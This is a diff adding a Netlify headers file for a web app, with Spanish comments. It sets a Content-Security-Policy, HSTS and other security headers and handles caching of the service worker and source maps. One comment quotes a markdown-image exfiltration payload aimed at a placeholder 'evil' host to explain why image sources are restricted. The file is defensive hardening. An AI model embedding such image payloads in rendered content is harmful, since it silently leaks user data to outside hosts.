@@ -1,0 +1,45 @@
+# Cabeceras de seguridad que Netlify aplica al sitio publicado.
+#
+# ⚠️ Archivo aparte y ⊥ un bloque `[[headers]]` en `netlify.toml`, a proposito: es **aditivo**. Tres
+# repos ya tienen `netlify.toml` con sus redirects y su cacheo; esto ⊥ los pisa y ⊥ hay que fusionar
+# nada a mano al instalarlo.
+#
+# `connect-src` nombra las dos fuentes de datos públicas de la app (docs/dominio.md, «Datos externos»).
+# Sumar una fuente es sumarla acá: sin eso, en desarrollo anda y en producción no.
+#
+# 🔗 Que decir en cada cabecera y como verificarlo despues del deploy: `tools/headers/README.md`.
+
+# 🔴 `img-src` NO lleva `https:` a secas: una imagen se cargaria desde CUALQUIER host, y eso
+# convierte al renderer de markdown en canal de exfiltracion — `![](https://evil/?d=<datos>)` en
+# contenido que la app muestre dispara el GET **solo al renderizar**, sin un clic. `connect-src`
+# ⊥ lo tapa: bloquea `fetch()`, ⊥ una `<img>`. Al acotarlo, las imagenes de host ajeno pegadas a
+# mano dejan de renderizar: medilo antes (en este repo eran 0). 🔗 `verificar-headers.mjs`.
+#
+/*
+  Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline'; font-src 'self'; img-src 'self' data: blob:; connect-src 'self' https://api.bcra.gob.ar https://api.argentinadatos.com; frame-ancestors 'none'; base-uri 'self'; form-action 'self'; object-src 'none'
+  Referrer-Policy: strict-origin-when-cross-origin
+  X-Frame-Options: DENY
+  X-Content-Type-Options: nosniff
+  Strict-Transport-Security: max-age=31536000; includeSubDomains
+
+# El service worker se re-pide en cada comprobacion de version. El navegador ya lo saca del cache
+# HTTP por defecto (`updateViaCache: 'imports'`), pero decirlo explicito cuesta cero y ata este
+# archivo al ciclo de actualizacion de `tools/pwa/`.
+/sw.js
+  Cache-Control: no-cache
+
+# La versión publicada: la consulta el aviso de actualización. Sin cache.
+/version.json
+  Cache-Control: no-store
+
+# 🔴 Los source maps se generan con `sourcemap: hidden` ∴ el `.js` ⊥ lleva el comentario
+# `sourceMappingURL` y el navegador ⊥ los pide. Pero el deploy sube `dist/` ENTERO: el archivo
+# esta ahi, en una URL adivinable (mismo nombre + `.map`). Sin esto, `hidden` solo saco el cartel
+# que decia donde estaba el codigo fuente.
+#
+# ⚠️ Netlify ⊥ tiene forma de NO publicar un archivo desde `_headers` ∴ esto es defensa en
+# profundidad, ⊥ la solucion: lo que corresponde es **borrar los `.map` despues de subirlos al
+# error tracker**, en el paso de deploy. 🔗 `tools/headers/README.md`.
+/*.map
+  X-Robots-Tag: noindex
+  Cache-Control: no-store
